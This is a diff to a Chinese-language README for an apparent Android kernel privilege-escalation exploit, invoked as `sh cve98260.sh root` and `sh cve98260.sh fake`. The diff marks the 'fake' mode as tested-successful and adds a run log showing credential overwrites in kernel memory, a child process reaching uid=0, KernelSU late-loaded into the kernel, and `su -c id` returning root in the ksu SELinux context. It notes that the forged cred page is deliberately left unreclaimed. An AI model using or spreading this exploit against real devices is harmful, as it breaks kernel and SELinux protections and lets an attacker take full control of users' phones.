@@ -32,7 +32,7 @@ KernelSU 得到 `u:r:ksu:s0` 的常驻会话。
 |---|---|---|
 | 一次性 real cred root | `sh cve98260.sh root`（=`timer` 无参） | ✅ 实测 `uid=0 … u:r:shell:s0` + `ROOT_SHELL_OK` |
 | 只读侦察（不写内核） | `recon probe / ids / leak / prep` | ✅ 全部实测 |
-| KernelSU late-load | `sh cve98260.sh fake` | ⚠️ 概率性：成功过（见 proof.png），也 park 过两次 |
+| KernelSU late-load | `sh cve98260.sh fake` | ✅ 实测 `late-load rc=0` / `KSU_LOADED` / `su -c id` → `u:r:ksu:s0`（成功也必 park，重启即清） |
 
 `root` 实测节选：
 
@@ -45,6 +45,29 @@ KernelSU 得到 `u:r:ksu:s0` 的常驻会话。
 uid=0(root) gid=0(root) … context=u:r:shell:s0
 u:r:shell:s0 ROOT_SHELL_OK
 ```
+
+`fake` 实测节选（`late-load` 成功后模块 `Live`，`su` 落入 `u:r:ksu:s0`）：
+
+```
+[+] cred writes landed, waking child
+[child] woke uid=0 euid=0
+[fake] child uid=0 euid=0; forking worker
+[ksu] start uid=0 selinux=Permissive
+[ksu] ksud=…/com.resukisu.resukisu…/lib/arm64/libksud.so version=ksud 4.2.0-rc3 (uapi: 4)
+[ksu] late-load rc=0
+KSU_LOADED
+[+] child exit status=0
+
+$ grep -i kernelsu /proc/modules
+kernelsu 249856 1 - Live …
+$ su -c id
+uid=0(root) gid=0(root) groups=0(root) context=u:r:ksu:s0
+$ getenforce
+Enforcing
+```
+
+`fake` 成功时同样以 `parking without reap` 结尾——伪造 cred 页不回收，属设计；此时模块已生效，
+用完重启即可清干净。
 
 `fake` 失败时的行为（**这是设计，不是 bug**）：
 
